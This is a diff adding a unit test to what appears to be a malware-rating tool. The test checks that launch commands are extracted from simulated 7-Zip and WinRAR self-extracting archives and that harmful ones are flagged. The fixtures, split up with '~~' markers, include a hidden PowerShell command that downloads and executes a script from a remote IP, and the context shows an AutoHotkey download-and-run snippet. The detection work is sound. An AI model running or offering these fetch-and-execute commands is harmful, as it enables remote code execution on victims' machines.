@@ -90,6 +90,20 @@ class AddIns(unittest.TestCase):
         for fine in (b'"dxwsetup.exe" /windowsupdate', b'cmd /c install.bat', P('power~~shell.exe -ExecutionPolicy Bypass -File install.ps1').encode()):
             self.assertNotIn('setup that runs', ' '.join(rate('a.exe', program([(10, 'RUNPROGRAM', fine + b'\0')]))[1]))
 
+    def test_the_command_of_a_self_extracting_archive(self):
+        stub, bad = program([('ICON', 'A', b'1234')]), P('power~~shell -w hid~~den -c I~~EX(New-Object Net.Web~~Client).Down~~loadString(\'http://45.83.12.9/a\')')
+        seven = lambda s: stub + (';!@Install@!UTF-8!\r\nTitle="A"\r\n' + s + '\r\n;!@InstallEnd@!').encode() + b'7z\xbc\xaf\x27\x1c' + b'\0' * 90
+        winrar = lambda s: stub + b'Rar!\x1a\x07\x01\0' + b'\1\2CMT' + ('Path=%temp%\r\nSilent=1\r\nSetup=' + s + '\r\n').encode() + b'\0' * 90
+        end = len(stub)
+        self.assertEqual(A.after_unpacking(seven('RunProgram="hidcon:nowait:a.exe \\"b c\\""'), end), ['a.exe "b c"'])
+        self.assertEqual(A.after_unpacking(seven('ExecuteFile="a.exe"\r\nExecuteParameters="/s"'), end), ['a.exe /s'])
+        self.assertEqual(A.after_unpacking(winrar('setup.exe /s'), end), ['setup.exe /s'])
+        self.assertEqual(A.after_unpacking(stub + b'Setup=a.exe', end), [])
+        for data in (seven('RunProgram="hidcon:' + bad + '"'), winrar(bad)):
+            self.assertIn('setup that runs a harmful command', ' '.join(rate('a.exe', data)[1]))
+        for data in (seven('RunProgram="setup.exe"'), winrar('cmd /c install.bat')):
+            self.assertNotIn('setup that runs', ' '.join(rate('a.exe', data)[1]))
+
     def test_the_script_of_a_program(self):
         bad = P('#NoTrayIcon\nUrlDown~~loadToFile, http://45.83.12.9/a.exe, %A_Temp%\\a.exe\nR~~un, %A_Temp%\\a.exe,, Hide\n').encode()
         fine = rate('a.exe', program([(10, '>AUTOHOTKEY SCRIPT<', b'#Persistent\n^!n::Run, notepad.exe\nreturn\n')]))[0]
